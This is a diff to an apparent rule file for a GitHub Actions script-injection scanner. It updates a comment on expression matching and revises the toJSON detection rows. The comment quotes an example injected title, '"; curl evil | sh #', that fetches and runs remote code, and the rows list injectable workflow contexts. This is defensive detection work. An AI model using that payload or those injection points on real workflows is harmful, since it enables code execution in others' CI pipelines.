@@ -350,15 +350,17 @@ sql	execSQL(	db.execSQL(sql);
 # review, discussion, commit or branch name) is pasted into the step's
 # script text before the shell runs, so a title such as
 # `"; curl evil | sh #` runs as a command. A row starting with "${{" is
-# an expression row (#585, ADR 0017 amendment): its rest is lowercase
-# names joined by "."; it matches "${{", then any spaces, tabs or line
-# breaks, then the names in any ASCII letter case, each after the first
-# written ".name" or "['name']" (the last name is a prefix, so its "']"
-# is not needed), as the Actions evaluator reads them. Still missed, left
-# to discovery: blanks around "." or inside "[ ]", a non-ASCII index
-# string, and a context that is not first in the expression (after an
-# operator or parenthesis, or wrapped: join(...), format(...)). The toJSON rows
-# below are exact. Lines outside a script also hit: the env: or
+# an expression row (#585, #622, ADR 0017 amendments): its rest is
+# lowercase names joined by "."; it matches "${{", then the names in any
+# ASCII letter case, each after the first written ".name" or "['name']"
+# (the last name is a prefix, so its "']" is not needed), with any
+# spaces, tabs or line breaks after "${{", around "." and inside "[ ]",
+# as the Actions evaluator reads them. A row "${{ fn(names" names a call,
+# closed or not by ")": it matches fn in any case wherever the call sits
+# in an expression (the toJSON rows below). Still missed, left to
+# discovery: a non-ASCII index string, and a context that is not first in
+# the expression (after an operator or parenthesis, or wrapped:
+# join(...), format(...)). Lines outside a script also hit: the env: or
 # with: line that moves such a value into a variable or an action input
 # (only its "$VAR" use is safe, and that line does not hit), a
 # concurrency group:, cache key: or run-name: holding github.head_ref,
@@ -394,9 +396,6 @@ shell	${{ github.event.workflow_run.display_title	run: echo "${{ github.event.wo
 shell	${{ github.event.workflow_run.pull_requests	run: echo "${{ github.event.workflow_run.pull_requests[0].head.ref }}"
 shell	${{ github.event.merge_group.head_commit.message	run: echo "${{ github.event.merge_group.head_commit.message }}"
 shell	${{ github.event.check_suite.head_branch	run: git checkout "${{ github.event.check_suite.head_branch }}"
-shell	toJSON(github)	run: echo '${{ toJSON(github) }}'
-shell	toJson(github)	run: echo '${{ toJson(github) }}'
-shell	toJSON(github.event)	run: echo '${{ toJSON(github.event) }}'
-shell	toJSON(github.event.	run: echo '${{ toJSON(github.event.issue) }}'
-shell	toJson(github.event)	run: echo '${{ toJson(github.event) }}'
-shell	toJson(github.event.	run: echo '${{ toJson(github.event.issue) }}'
+shell	${{ tojson(github)	run: echo '${{ toJSON(github) }}'
+shell	${{ tojson(github.event)	run: echo '${{ toJson( github.event ) }}'
+shell	${{ tojson(github.event.	run: echo '${{ toJSON(github.event.issue) }}'
